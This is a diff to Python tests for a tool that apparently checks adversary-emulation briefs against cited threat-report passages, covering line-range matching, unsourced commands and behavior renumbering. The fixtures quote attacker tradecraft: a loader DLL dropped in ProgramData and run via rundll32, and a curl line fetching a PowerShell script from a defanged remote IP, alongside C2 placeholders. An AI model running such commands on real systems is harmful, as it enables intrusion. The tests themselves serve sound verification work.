@@ -661,13 +661,16 @@ def offered(number: int, report_id: int = 7, ordinal: int | None = None) -> brie
         actions=[],
         ordinal=ordinal or number * 2,
         passages=[
-            *brief_job._cited_passage(
-                [
-                    "The loader is  copied to C:\\ProgramData\\Intel\\wsc.dll and",
-                    "",
-                    "started with `rundll32 wsc.dll,Run` by the task.",
-                ],
-                40,
+            # Three ranges, two of them side by side.
+            *brief_job._cited_passages(
+                {
+                    40: "The loader is  copied to C:\\ProgramData\\Intel\\wsc.dll and",
+                    41: "",
+                    42: "started with `rundll32 wsc.dll,Run` by the task.",
+                    43: "| Name | Value of it |",
+                    44: "| Run | wsc.conf.bak |",
+                    50: "The task is named Updater.",
+                }
             ),
             *brief_job._passage("detail", "curl -o C:\\Temp\\a.ps1 hxxp://203.0.113.7/a.ps1"),
             *brief_job._passage("statement", "The actor copied a loader and started it."),
@@ -698,6 +701,13 @@ def inputs(*behaviors: brief_job.Offered) -> brief_job.Inputs:
         ("curl -o C:\\Temp\\a.ps1 hxxp://203.0.113.7/a.ps1", ("detail", None, None)),
         ("The actor copied a loader", ("statement", None, None)),
         ("copied to C:\\ProgramData\\Intel\\wcs.dll", None),
+        # A table's own bars are part of it, with the request's margin or without.
+        ("| Name | Value of it |\n| Run | wsc.conf.bak |", ("lines", 43, 44)),
+        ("    | | Name | Value of it |\n    | | Run | wsc.conf.bak |", ("lines", 43, 44)),
+        ("by the task. | Name | Value", ("lines", 42, 43)),
+        # Lines that do not follow one another are not one text.
+        ("wsc.conf.bak | The task is named", None),
+        ("The task is named Updater.", ("lines", 50, 50)),
         # Too short to prove anything.
         ("wsc.dll", None),
     ],
@@ -712,17 +722,25 @@ def test_code_in_a_procedure_is_looked_up_in_the_steps_behaviors() -> None:
     procedure = (
         "Copy the loader to `C:\\ProgramData\\Intel\\wsc.dll`, fetch the script with "
         "`curl -o C:\\Temp\\a.ps1 <C2_URL>` and start `rundll32 wsc.dll,Run`. Then run "
-        "`rundll32 <DLL>,Start <A> <B> <C>`, write `C:\\ProgramData\\Intle\\wsc.dll`, `<C2_HOST>` and `cd`."
+        "`rundll32 <DLL>,Start <A> <B> <C>`, write `C:\\ProgramData\\Intle\\wsc.dll`, `<C2_HOST>` and `cd`. "
+        "Read `wsc.conf`, `wsc.conf.bak` and `wsc.dll`; run `ssh <TARGET_ADDRESS>`, `dll32 wsc.dll,Run` "
+        "and ``rundll32 `wsc.dll,Run``."
     )
     assert brief_job._unsourced(procedure, [offered(1)]) == [
         "rundll32 <DLL>,Start <A> <B> <C>",
         "C:\\ProgramData\\Intle\\wsc.dll",
+        # Part of a longer name, a command with only a placeholder after
+        # it, part of a word, and a span that holds a backtick.
+        "wsc.conf",
+        "ssh <TARGET_ADDRESS>",
+        "dll32 wsc.dll,Run",
+        "rundll32 `wsc.dll,Run",
     ]
 
 
 def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> None:
     answer = draft(
-        objective="Emulate B1, then B2 (not B9). Start at B1.",
+        objective="Emulate B1, then B2 (not B9). Start at B1/B2.",
         actors=[],
         tools=[],
         steps=[
@@ -738,7 +756,7 @@ def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> No
     )
     counted: dict[str, int] = {}
     one = brief_job.check(answer, inputs(offered(1), offered(2)), counted)
-    assert one.objective == "Emulate B2, then B4 (not B9). Start at B2."
+    assert one.objective == "Emulate B2, then B4 (not B9). Start at B2/B4."
     (step,) = one.steps
     assert step.title == "Start the loader (B4)"
     assert step.procedure == (
@@ -747,7 +765,7 @@ def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> No
     assert (step.cites, step.unsourced) == ([], ["B1.exe /B2", "B2.exe"])
     assert one.uncertainties == ["B4 gives no user."]
     assert (one.not_reproduced[0].what, one.not_reproduced[0].why) == ("B2", "B4 does it.")
-    assert counted == {"relabelled": 8}
+    assert counted == {"relabelled": 9}
     # From two reports, a number alone would not say which behavior.
     two = brief_job.check(answer, inputs(offered(1), offered(2, report_id=8)), {})
     assert two.objective.startswith("Emulate B2 of report 7, then B4 of report 8 (not B9).")
